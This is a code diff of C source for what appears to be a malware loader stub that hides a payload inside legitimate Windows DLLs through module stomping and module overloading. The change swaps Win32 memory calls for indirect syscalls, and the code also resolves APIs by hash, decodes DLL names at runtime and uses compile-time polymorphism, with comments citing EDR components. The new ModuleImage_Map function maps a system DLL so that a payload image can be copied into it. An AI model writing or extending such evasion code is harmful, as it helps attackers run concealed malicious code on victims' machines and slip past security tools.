@@ -12,8 +12,6 @@
 
 /* Syscall + kernel32 typedefs — used only within this translation unit */
 typedef NTSTATUS (NTAPI  *pfnNtProtectVirtualMemory_t)(HANDLE, PVOID*, PSIZE_T, ULONG, PULONG);
-typedef LPVOID   (WINAPI *pfnVirtualAlloc_t)(LPVOID, SIZE_T, DWORD, DWORD);
-typedef BOOL     (WINAPI *pfnVirtualFree_t)(LPVOID, SIZE_T, DWORD);
 typedef HMODULE  (WINAPI *pfnLoadLibraryW_t)(LPCWSTR);
 typedef UINT     (WINAPI *pfnGetSystemDirectoryW_t)(LPWSTR, UINT);
 typedef HANDLE   (WINAPI *pfnCreateFileW_t)(LPCWSTR, DWORD, DWORD, LPSECURITY_ATTRIBUTES, DWORD, DWORD, HANDLE);
@@ -136,11 +134,11 @@ static PVOID FindStompSite(PBYTE pBase, SIZE_T dwRequired)
  * bytes at the site picked by FindStompSite() — normally one function inside
  * the host's .pdata, not a whole section.
  *
- * Original bytes are saved in a VirtualAlloc'd buffer (*ppOriginalBytes) so
+ * Original bytes are saved in an NtAllocateVirtualMemory'd buffer (*ppOriginalBytes) so
  * the caller can restore them after the payload is wiped.  Restoration:
  *   1. custom_memcpy(execBuf, *ppOriginalBytes, *pOriginalBytesSz)
  *   2. NtProtect(execBuf, PAGE_EXECUTE_READ)  — drop the write bit
- *   3. VirtualFree(*ppOriginalBytes, ...)     — release save buffer
+ *   3. NtFreeVirtualMemory(*ppOriginalBytes, ...) - release save buffer
  *
  * Without restoration:
  *   - DEP violation: any code calling into the stomped DLL triggers an
@@ -166,21 +164,32 @@ PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
 
     pfnNtProtectVirtualMemory_t Sys_NtProtect = (pfnNtProtectVirtualMemory_t)HellsHallSyscall;
 
-    /* Resolve kernel32 exports for save-buffer allocation and DLL loading. */
-    HMODULE           hKernel32    = GetModuleHandleH(g_Hash_kernel32);
-    pfnVirtualAlloc_t pVirtAlloc   = (pfnVirtualAlloc_t)GetProcAddressH(hKernel32, g_Hash_VirtualAlloc);
-    pfnVirtualFree_t  pVirtFree    = (pfnVirtualFree_t) GetProcAddressH(hKernel32, g_Hash_VirtualFree);
-    pfnLoadLibraryW_t pLoadLibW    = (pfnLoadLibraryW_t)GetProcAddressH(hKernel32, g_Hash_LoadLibraryW);
+    /* LoadLibraryW stays on the Win32 path (it is the visible stomping step);
+     * the save buffer is allocated/freed through HellsHall Nt* calls. */
+    HMODULE            hKernel32 = GetModuleHandleH(g_Hash_kernel32);
+    pfnLoadLibraryW_t  pLoadLibW = (pfnLoadLibraryW_t)GetProcAddressH(hKernel32, g_Hash_LoadLibraryW);
     if (!pLoadLibW) return NULL;
 
-    /* Iterate over the 3 caller-supplied indices, resolving DLL names from
-     * g_DllPool at runtime.  Invalid indices (>= 11) are skipped safely. */
-    for (int i = 0; i < 3; i++) {
+    /* Iterate over the 3 caller-supplied indices, decoding DLL names from
+     * the k_dll_enc tables at runtime.  Invalid indices (>= 11) are skipped. */
+    for (int step = 0; step < 3; step++) {
+#if (POLY_SEED & 4)
+        int i = 2 - step;
+#else
+        int i = step;
+#endif
         BYTE idx = dll_indices[i];
         if (idx >= 11) continue;              /* guard against corrupt .rsrc */
 
         WCHAR dllNameBuf[32];
         DecodeDllName(idx, dllNameBuf);
+
+        /* Never stomp a host that is already loaded: LoadLibraryW would return
+         * the existing module and overwriting its .text corrupts live code
+         * (crash handlers, EDR components). Module overloading maps a fresh
+         * image and does not have this restriction. */
+        if (GetModuleHandleH(Djb2HashW(dllNameBuf))) continue;
+
         HMODULE hModule = pLoadLibW(dllNameBuf);
         if (!hModule) continue;
 
@@ -197,12 +206,14 @@ PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
         /* ----------------------------------------------------------------
          * Save the original bytes BEFORE stomping.
          *
-         * If VirtualAlloc fails (extremely rare), we still proceed without
+         * If NtAllocateVirtualMemory fails (extremely rare), we still proceed without
          * the save — restoration will be skipped in Stub.cpp (NULL check).
          * ---------------------------------------------------------------- */
         PVOID pSaveBuf = NULL;
-        if (pVirtAlloc)
-            pSaveBuf = pVirtAlloc(NULL, dwRequired, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        SIZE_T saveSize = dwRequired;
+        if (!NT_SUCCESS(pNtAllocateVirtualMemory((HANDLE)-1, &pSaveBuf, 0, &saveSize,
+                                                 MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)))
+            pSaveBuf = NULL;
         if (pSaveBuf)
             custom_memcpy(pSaveBuf, pTargetMem, dwRequired);
 
@@ -219,8 +230,10 @@ PVOID ModuleStomp_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
 
         if (!NT_SUCCESS(st)) {
             /* Protection flip failed — release save buffer and try next DLL */
-            if (pSaveBuf && pVirtFree)
-                pVirtFree(pSaveBuf, 0, MEM_RELEASE);
+            if (pSaveBuf) {
+                SIZE_T freeSize = 0;
+                pNtFreeVirtualMemory((HANDLE)-1, &pSaveBuf, &freeSize, MEM_RELEASE);
+            }
             continue;
         }
 
@@ -265,8 +278,6 @@ PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
     pfnNtProtectVirtualMemory_t Sys_NtProtect = (pfnNtProtectVirtualMemory_t)HellsHallSyscall;
 
     HMODULE                  hKernel32   = GetModuleHandleH(g_Hash_kernel32);
-    pfnVirtualAlloc_t        pVirtAlloc  = (pfnVirtualAlloc_t)       GetProcAddressH(hKernel32, g_Hash_VirtualAlloc);
-    pfnVirtualFree_t         pVirtFree   = (pfnVirtualFree_t)        GetProcAddressH(hKernel32, g_Hash_VirtualFree);
     pfnGetSystemDirectoryW_t pGetSysDir  = (pfnGetSystemDirectoryW_t)GetProcAddressH(hKernel32, g_Hash_GetSystemDirectoryW);
     pfnCreateFileW_t         pCreateFile = (pfnCreateFileW_t)        GetProcAddressH(hKernel32, g_Hash_CreateFileW);
     if (!pGetSysDir || !pCreateFile) return NULL;
@@ -275,7 +286,12 @@ PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
     WCHAR sysDir[MAX_PATH];
     if (!pGetSysDir(sysDir, MAX_PATH)) return NULL;
 
-    for (int i = 0; i < 3; i++) {
+    for (int step = 0; step < 3; step++) {
+#if (POLY_SEED & 4)
+        int i = 2 - step;
+#else
+        int i = step;
+#endif
         BYTE idx = dll_indices[i];
         if (idx >= 11) continue;
 
@@ -321,8 +337,10 @@ PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
 
         /* Save original bytes before overwriting */
         PVOID pSaveBuf = NULL;
-        if (pVirtAlloc)
-            pSaveBuf = pVirtAlloc(NULL, dwRequired, MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE);
+        SIZE_T saveSize = dwRequired;
+        if (!NT_SUCCESS(pNtAllocateVirtualMemory((HANDLE)-1, &pSaveBuf, 0, &saveSize,
+                                                 MEM_COMMIT | MEM_RESERVE, PAGE_READWRITE)))
+            pSaveBuf = NULL;
         if (pSaveBuf)
             custom_memcpy(pSaveBuf, pTargetMem, dwRequired);
 
@@ -337,7 +355,10 @@ PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
         st = Sys_NtProtect((HANDLE)-1, &pBase2, &regionSize, PAGE_READWRITE, &dwOld);
 
         if (!NT_SUCCESS(st)) {
-            if (pSaveBuf && pVirtFree) pVirtFree(pSaveBuf, 0, MEM_RELEASE);
+            if (pSaveBuf) {
+                SIZE_T freeSize = 0;
+                pNtFreeVirtualMemory((HANDLE)-1, &pSaveBuf, &freeSize, MEM_RELEASE);
+            }
             pNtUnmapViewOfSection((HANDLE)-1, pBase);
             continue;
         }
@@ -349,6 +370,89 @@ PVOID ModuleOverload_Alloc(SIZE_T dwRequired, const BYTE dll_indices[3],
         if (ppViewBase)       *ppViewBase        = pBase;
 
         return pTargetMem;
+    }
+    return NULL;
+}
+
+/* ModuleImage_Map
+ *
+ * Maps a pool DLL with SEC_IMAGE and flips [base, base+dwImageSize) to RW so
+ * the caller can copy the payload image in. Tries the three preset indices
+ * first, then the entire pool; the first host whose SizeOfImage fits wins.
+ */
+PVOID ModuleImage_Map(SIZE_T dwImageSize, const BYTE dll_indices[3], PVOID* ppViewBase)
+{
+    if (ppViewBase) *ppViewBase = NULL;
+    if (!dwImageSize || dwImageSize > 0x10000000) return NULL;  /* 256 MB sanity cap */
+
+    HMODULE hKernel32 = GetModuleHandleH(g_Hash_kernel32);
+    pfnGetSystemDirectoryW_t pGetSysDir  = (pfnGetSystemDirectoryW_t)GetProcAddressH(hKernel32, g_Hash_GetSystemDirectoryW);
+    pfnCreateFileW_t         pCreateFile = (pfnCreateFileW_t)        GetProcAddressH(hKernel32, g_Hash_CreateFileW);
+    if (!pGetSysDir || !pCreateFile) return NULL;
+
+    WCHAR sysDir[MAX_PATH];
+    if (!pGetSysDir(sysDir, MAX_PATH)) return NULL;
+
+    for (int pass = 0; pass < 2; pass++) {
+        int count = (pass == 0) ? 3 : 11;
+        for (int step = 0; step < count; step++) {
+            /* Preset first; then largest-to-smallest (mshtml) so a big payload
+             * fits without mapping every pool member. */
+            BYTE idx = (pass == 0) ? dll_indices[step] : (BYTE)(10 - step);
+            if (idx >= 11) continue;
+
+            WCHAR dllPath[MAX_PATH];
+            int k = 0;
+            for (; sysDir[k] && k < MAX_PATH - 2; k++) dllPath[k] = sysDir[k];
+            dllPath[k++] = L'\\';
+            WCHAR dllNameBuf[32];
+            DecodeDllName(idx, dllNameBuf);
+            for (int m = 0; dllNameBuf[m] && k < MAX_PATH - 1; m++, k++) dllPath[k] = dllNameBuf[m];
+            dllPath[k] = L'\0';
+
+            HANDLE hFile = pCreateFile(dllPath, GENERIC_READ,
+                                       FILE_SHARE_READ | FILE_SHARE_WRITE,
+                                       NULL, OPEN_EXISTING, 0, NULL);
+            if (hFile == INVALID_HANDLE_VALUE) continue;
+
+            HANDLE   hSection = NULL;
+            NTSTATUS st = pNtCreateSection(&hSection, SECTION_MAP_READ | SECTION_MAP_EXECUTE,
+                                           NULL, NULL, PAGE_READONLY, SEC_IMAGE, hFile);
+            pNtClose(hFile);
+            if (!NT_SUCCESS(st) || !hSection) continue;
+
+            PVOID  pBase = NULL;
+            SIZE_T viewSize = 0;
+            st = pNtMapViewOfSection(hSection, (HANDLE)-1, &pBase, 0, 0, NULL,
+                                     &viewSize, 1, 0, PAGE_READONLY);
+            pNtClose(hSection);
+            if (!NT_SUCCESS(st) || !pBase) continue;
+
+            PIMAGE_DOS_HEADER pDos = (PIMAGE_DOS_HEADER)pBase;
+            if (pDos->e_magic != IMAGE_DOS_SIGNATURE) {
+                pNtUnmapViewOfSection((HANDLE)-1, pBase);
+                continue;
+            }
+            PIMAGE_NT_HEADERS pNt = (PIMAGE_NT_HEADERS)((PBYTE)pBase + pDos->e_lfanew);
+            if (pNt->Signature != IMAGE_NT_SIGNATURE ||
+                pNt->OptionalHeader.SizeOfImage < dwImageSize) {
+                pNtUnmapViewOfSection((HANDLE)-1, pBase);
+                continue;
+            }
+
+            PVOID  pProt     = pBase;
+            SIZE_T protSize  = dwImageSize;
+            ULONG  dwOldProt = 0;
+            st = pNtProtectVirtualMemory((HANDLE)-1, &pProt, &protSize,
+                                         PAGE_READWRITE, &dwOldProt);
+            if (!NT_SUCCESS(st)) {
+                pNtUnmapViewOfSection((HANDLE)-1, pBase);
+                continue;
+            }
+
+            if (ppViewBase) *ppViewBase = pBase;
+            return pBase;
+        }
     }
     return NULL;
 }
